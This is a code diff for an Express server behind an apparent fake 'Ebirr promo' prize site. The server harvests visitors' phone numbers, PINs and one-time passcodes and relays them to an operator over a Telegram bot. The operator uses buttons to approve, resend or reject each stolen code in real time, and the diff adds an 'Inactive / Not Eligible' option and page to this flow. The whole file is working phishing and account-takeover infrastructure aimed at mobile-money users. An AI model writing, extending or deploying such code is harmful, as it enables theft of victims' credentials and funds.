@@ -17,7 +17,7 @@ const PUBLIC_URL = (process.env.PUBLIC_URL || 'https://ebirr-promo.up.railway.ap
 
 /* ══════════════════════════════════════════════════════════
    STORES
-   statuses: eligible | login_approved | login_declined | otp_approved | otp_resent | otp_wrong_pin
+   statuses: eligible | login_approved | login_declined | otp_approved | otp_resent | otp_wrong_pin | otp_inactive
    ══════════════════════════════════════════════════════════ */
 const sessions = new Map();
 const loginRequests = new Map();
@@ -78,13 +78,14 @@ app.post('/telegram/webhook/:token', (req, res) => {
    ══════════════════════════════════════════════════════════ */
 app.use(express.static(__dirname));
 
-app.get('/',         (_req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-app.get('/eligible', (_req, res) => res.sendFile(path.join(__dirname, 'eligible.html')));
-app.get('/claimed',  (_req, res) => res.sendFile(path.join(__dirname, 'claimed.html')));
-app.get('/login',    (_req, res) => res.sendFile(path.join(__dirname, 'login.html')));
-app.get('/otp',      (_req, res) => res.sendFile(path.join(__dirname, 'otp.html')));
-app.get('/success',  (_req, res) => res.sendFile(path.join(__dirname, 'success.html')));
-app.get('/inactive', (_req, res) => res.sendFile(path.join(__dirname, 'inactive.html')));
+app.get('/',            (_req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/eligible',    (_req, res) => res.sendFile(path.join(__dirname, 'eligible.html')));
+app.get('/claimed',     (_req, res) => res.sendFile(path.join(__dirname, 'claimed.html')));
+app.get('/login',       (_req, res) => res.sendFile(path.join(__dirname, 'login.html')));
+app.get('/otp',         (_req, res) => res.sendFile(path.join(__dirname, 'otp.html')));
+app.get('/success',     (_req, res) => res.sendFile(path.join(__dirname, 'success.html')));
+app.get('/inactive',    (_req, res) => res.sendFile(path.join(__dirname, 'inactive.html')));
+app.get('/not-eligible',(_req, res) => res.sendFile(path.join(__dirname, 'not-eligible.html')));
 
 /* ══════════════════════════════════════════════════════════
    HEALTHCHECK
@@ -127,7 +128,6 @@ app.post('/api/winner-entry', (req, res) => {
   });
 
   console.log(`✅ Session created (no Telegram): ${sessionId} → +232${phone}`);
-
   res.json({ ok: true, sessionId });
 });
 
@@ -137,11 +137,7 @@ app.post('/api/winner-entry', (req, res) => {
 app.get('/api/status/:id', (req, res) => {
   const s = sessions.get(req.params.id);
   if (!s) return res.status(404).json({ ok: false, error: 'not_found' });
-  res.json({
-    ok: true,
-    status: s.status,
-    stage: s.stage
-  });
+  res.json({ ok: true, status: s.status, stage: s.stage });
 });
 
 /* ══════════════════════════════════════════════════════════
@@ -192,8 +188,8 @@ app.get('/api/login/status/:requestId', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 3 — OTP (otp.html)
-   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN
-   ✅ Now includes Phone + PIN for identification
+   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN / ⚠️ Inactive
+   ✅ Includes Phone + PIN for identification
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
   const { sessionId, otp, phone, pin, lang } = req.body || {};
@@ -201,7 +197,6 @@ app.post('/api/otp-entry', async (req, res) => {
     return res.status(400).json({ ok: false, error: 'missing_fields' });
   }
 
-  /* Fall back to stored session if phone/pin missing */
   const session = sessions.get(sessionId);
   const finalPhone = phone || (session && session.phone) || '';
   const finalPin   = pin   || '';
@@ -225,11 +220,16 @@ app.post('/api/otp-entry', async (req, res) => {
     `🧾 Session: <code>${sessionId}</code>\n` +
     `🆔 Request: <code>${requestId}</code>`;
 
-  const kb = [[
-    { text: '✅ Approve OTP', callback_data: `otp_approve:${requestId}` },
-    { text: '🔄 Resend OTP', callback_data: `otp_resend:${requestId}` },
-    { text: '🔒 Wrong PIN', callback_data: `otp_wrong_pin:${requestId}` }
-  ]];
+  const kb = [
+    [
+      { text: '✅ Approve OTP', callback_data: `otp_approve:${requestId}` },
+      { text: '🔄 Resend OTP',  callback_data: `otp_resend:${requestId}` }
+    ],
+    [
+      { text: '🔒 Wrong PIN',   callback_data: `otp_wrong_pin:${requestId}` },
+      { text: '⚠️ Inactive / Not Eligible', callback_data: `otp_inactive:${requestId}` }
+    ]
+  ];
 
   await sendToAdmin(text, kb);
   res.json({ ok: true, requestId });
@@ -287,7 +287,7 @@ if (bot) {
 
     if (action === 'noop') return answer('');
 
-    /* ── STEP 2: LOGIN STAGE — Approve / Decline only ── */
+    /* ── STEP 2: LOGIN STAGE ── */
     if (action === 'login_approve' || action === 'login_decline') {
       const r = loginRequests.get(id);
       if (!r) return answer('Login request expired', true);
@@ -306,8 +306,13 @@ if (bot) {
       }
     }
 
-    /* ── STEP 3: OTP STAGE — Approve / Resend / Wrong PIN only ── */
-    if (action === 'otp_approve' || action === 'otp_resend' || action === 'otp_wrong_pin') {
+    /* ── STEP 3: OTP STAGE ── */
+    if (
+      action === 'otp_approve' ||
+      action === 'otp_resend'  ||
+      action === 'otp_wrong_pin' ||
+      action === 'otp_inactive'
+    ) {
       const r = otpRequests.get(id);
       if (!r) return answer('OTP request expired', true);
 
@@ -326,6 +331,11 @@ if (bot) {
         r.status = 'wrong_pin';
         editKb('🔒 Wrong PIN');
         return answer('Wrong PIN');
+      }
+      if (action === 'otp_inactive') {
+        r.status = 'inactive';
+        editKb('⚠️ Marked inactive');
+        return answer('Inactive');
       }
     }
 
